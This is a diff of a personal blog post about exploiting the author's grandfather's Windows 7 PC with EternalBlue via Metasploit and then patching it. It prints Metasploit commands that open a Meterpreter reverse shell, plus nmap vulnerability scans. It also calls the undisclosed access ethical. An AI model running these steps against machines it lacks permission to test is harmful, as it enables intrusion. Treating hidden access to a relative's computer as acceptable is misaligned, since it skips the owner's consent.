@@ -6,17 +6,17 @@ image: https://wallpapercg.com/download/hacker-3529x1960-22383.jpeg
 alt: "wallpaper"
 ---
 
-When I was a kid, I loved visiting my grandparents’ house. It wasn’t just about getting spoiled with snacks or hearing Grandpa’s never-ending stories from the good old days — it was about the one thing that stood out in their house like a glowing treasure: Grandpa’s old desktop PC. This wasn’t any sleek, modern machine, no sir. This was the ancient HP Compaq 6200 Pro SFF PC running Windows 7, a relic from another time that probably had more dust than RAM. But to me, it was a playground.
+When I was a kid, I loved visiting my grandparents’ house. It wasn’t just about getting spoiled with snacks or hearing Grandpa’s never-ending stories from the good old days, it was about the one thing that stood out in their house like a glowing treasure: Grandpa’s old desktop PC. This wasn’t any sleek, modern machine, no sir. This was the ancient HP Compaq 6200 Pro SFF PC running Windows 7, a relic from another time that probably had more dust than RAM. But to me, it was a playground.
 
 ![Computer](https://miro.medium.com/v2/resize:fit:1100/format:webp/1*yorbSwOch3edGqJCOz_iUA.jpeg)
 
-I’d spend hours there, clicking away, playing all the classics — Solitaire, Minesweeper, and whatever else I could discover in the dusty folders on that old computer. It was the golden age of my digital childhood, and I had no idea that this humble machine would eventually be the subject of my first ethical hacking experiment.
+I’d spend hours there, clicking away, playing all the classics, Solitaire, Minesweeper, and whatever else I could discover in the dusty folders on that old computer. It was the golden age of my digital childhood, and I had no idea that this humble machine would eventually be the subject of my first ethical hacking experiment.
 
 Fast forward to 2020, when I started seriously diving into cybersecurity. I was reading books, watching tech news, and even starting my journey through Capture The Flag (CTF) challenges. That’s when I came across the infamous EternalBlue exploit, which really piqued my interest. If you’ve never heard of it, here’s the rundown: EternalBlue is an exploit that takes advantage of a vulnerability in Microsoft’s SMBv1 (Server Message Block) protocol, a system used to share files and printers over a network. This vulnerability was patched in March 2017, but it’s still out there on many unpatched systems.
 
 ![Computer](https://miro.medium.com/v2/resize:fit:1100/format:webp/1*Kx9fgzGAH95FQCAXuOrTyA.jpeg)
 
-Now, imagine me — fresh from my first CTF experience, all hyped up with my newfound knowledge — and then remembering Grandpa’s old PC sitting lonely in the corner of the room. Could it be? Could that ancient machine still be vulnerable to EternalBlue?
+Now, imagine me, fresh from my first CTF experience, all hyped up with my newfound knowledge and then remembering Grandpa’s old PC sitting lonely in the corner of the room. Could it be? Could that ancient machine still be vulnerable to EternalBlue?
 
 Let’s find out.
 
@@ -44,7 +44,7 @@ Well, well. Grandpa’s old machine was still running an outdated version of SMB
 
 ### Step 2: Launching the Metasploit Attack
 
-At this point, I was grinning like a mad scientist in a lab. But let’s be real here: I wasn’t doing this for any nefarious purposes. I just had to know what would happen. I fired up Metasploit, the hacker’s tool of choice for exploiting vulnerabilities, and set up the EternalBlue exploit. It was time to see if I could access Grandpa’s old PC — legally, of course.
+At this point, I was grinning like a mad scientist in a lab. But let’s be real here: I wasn’t doing this for any nefarious purposes. I just had to know what would happen. I fired up Metasploit, the hacker’s tool of choice for exploiting vulnerabilities, and set up the EternalBlue exploit. It was time to see if I could access Grandpa’s old PC, legally, of course.
 
 I entered the following command in the Metasploit console:
 ```
@@ -55,14 +55,14 @@ set payload windows/x64/meterpreter/reverse_tcp
 set LHOST <Your IP>
 run
 ```
-I was on the edge of my seat, fingers trembling. The screen was filled with messages, and then… bingo! The system was exploited, and I had a Meterpreter shell open, which gave me full control over Grandpa’s PC. I could see everything — the desktop, the files, the programs — and I had the ability to run commands as if I was physically sitting at the machine.
+I was on the edge of my seat, fingers trembling. The screen was filled with messages, and then… bingo! The system was exploited, and I had a Meterpreter shell open, which gave me full control over Grandpa’s PC. I could see everything, the desktop, the files, the programs and I had the ability to run commands as if I was physically sitting at the machine.
 
 ![Metasploit](https://miro.medium.com/v2/resize:fit:1100/format:webp/1*DW2adbfzrYOJVsKFzWkkYg.jpeg)
 
 ![Metasploit](https://miro.medium.com/v2/resize:fit:640/format:webp/1*O3qi3l9ljMwoWkZ9YL5CqA.jpeg)
 
 ### Step 3: Patching the Vulnerability
-Now that I had successfully accessed Grandpa’s old machine through the EternalBlue exploit, it was time to do what any responsible ethical hacker would do — patch the system and ensure it was secure. Grandpa didn’t need to know that his trusty old PC had been at risk. Here’s how I went about fixing things:
+Now that I had successfully accessed Grandpa’s old machine through the EternalBlue exploit, it was time to do what any responsible ethical hacker would do patch the system and ensure it was secure. Grandpa didn’t need to know that his trusty old PC had been at risk. Here’s how I went about fixing things:
 
 #### Option 1: Download and Install the Latest Windows Updates
 
@@ -112,7 +112,7 @@ nmap -p 445 --open --script smb-vuln-ms17-010 <Grandpa's PC IP>
 To my relief, the scan now returned with no vulnerability. Grandpa’s PC was safe, and I could breathe easy knowing I’d responsibly explored my curiosity without causing any harm.
 
 Final Thoughts
-As I closed the terminal, I couldn’t help but smile. Who would’ve thought my childhood adventures on Grandpa’s old desktop PC would lead to my first real ethical hack? I didn’t just play games on that computer — I learned how to protect it from potential threats in the process.
+As I closed the terminal, I couldn’t help but smile. Who would’ve thought my childhood adventures on Grandpa’s old desktop PC would lead to my first real ethical hack? I didn’t just play games on that computer, I learned how to protect it from potential threats in the process.
 
 Moral of the story? Always stay curious, never stop learning, and remember that even the oldest PCs can still teach you a thing or two (as long as you patch them afterward!).
 
